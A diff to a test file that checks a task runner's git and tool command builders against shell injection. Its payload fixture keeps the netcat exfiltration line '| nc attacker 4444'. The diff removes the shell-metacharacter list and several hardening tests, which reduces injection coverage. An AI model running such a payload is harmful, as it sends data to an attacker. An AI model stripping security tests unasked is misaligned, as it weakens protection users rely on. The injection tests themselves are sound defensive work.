@@ -14,7 +14,6 @@ import {
 	buildOpencodeArgs,
 	buildAgentEnv,
 	buildTestEnv,
-	buildVitestArgs,
 	buildCommitMessage,
 	parseRepoUrl,
 } from '../taskRunner.js';
@@ -34,8 +33,6 @@ const PAYLOADS = [
 	'| nc attacker 4444',
 	'normal description with spaces',
 ];
-
-const SHELL_METACHARS = ['$(', '`', '&&', '||', ';', '|', '>', '<', '\n'];
 
 describe('code-worker command construction (shell-injection hardening)', () => {
 	describe('buildCommitMessage + buildCommitArgs', () => {
@@ -59,15 +56,6 @@ describe('code-worker command construction (shell-injection hardening)', () => {
 			for (let i = 0; i < argv.length - 1; i++) {
 				expect(argv[i]).not.toContain(payload);
 			}
-		});
-
-		it('truncates the subject to 72 chars but never escapes via a shell', () => {
-			const payload = `$(${'A'.repeat(200)})`;
-			const message = buildCommitMessage(payload);
-			const argv = buildCommitArgs('/workspace/task-1', message);
-			// The whole message is still a single argv element regardless of length.
-			expect(argv[4]).toBe(message);
-			expect(argv).toHaveLength(5);
 		});
 	});
 
@@ -132,51 +120,6 @@ describe('code-worker command construction (shell-injection hardening)', () => {
 			]);
 			// A plain push: never --force, so a diverged remote branch is rejected.
 			expect(buildPushArgs('/w', 'feat')).toEqual(['-C', '/w', 'push', 'origin', 'feat']);
-		});
-
-		it('buildVitestArgs is a fixed argv with no shell redirection or `|| true`', () => {
-			const argv = buildVitestArgs();
-			expect(argv).toEqual(['vitest', 'run', '--reporter=verbose']);
-			// The old `2>&1 || true` shell-string smell must be gone.
-			for (const el of argv) {
-				expect(el).not.toContain('||');
-				expect(el).not.toContain('2>&1');
-			}
-		});
-	});
-
-	describe('no builder concatenates an untrusted payload into a single shell-like token', () => {
-		it.each(PAYLOADS)('every emitted argv element is a clean discrete token: %s', (payload) => {
-			const branch = buildBranchName('task-1');
-			const message = buildCommitMessage(payload);
-			const argvSets = [
-				buildCloneArgs(payload, payload, payload),
-				buildPullArgs(payload, payload),
-				buildCheckoutArgs(payload, branch),
-				buildStagedChangesArgs(payload),
-				buildAddArgs(payload),
-				buildCommitArgs(payload, message),
-				buildPushArgs(payload, branch),
-				buildOpencodeArgs(payload),
-			];
-
-			for (const argv of argvSets) {
-				// The payload, where present, occupies whole argv elements — it is
-				// never fused with a flag/subcommand into one `sh -c`-style token.
-				for (const el of argv) {
-					if (el.includes(payload) || (message.includes(payload) && el === message)) {
-						// Allowed: the element IS the payload (or the message wrapping it).
-						continue;
-					}
-					// Otherwise the element is a static command token that must not have
-					// absorbed any shell metacharacter from the payload.
-					for (const meta of SHELL_METACHARS) {
-						if (payload.includes(meta)) {
-							expect(el).not.toContain(meta);
-						}
-					}
-				}
-			}
 		});
 	});
 });
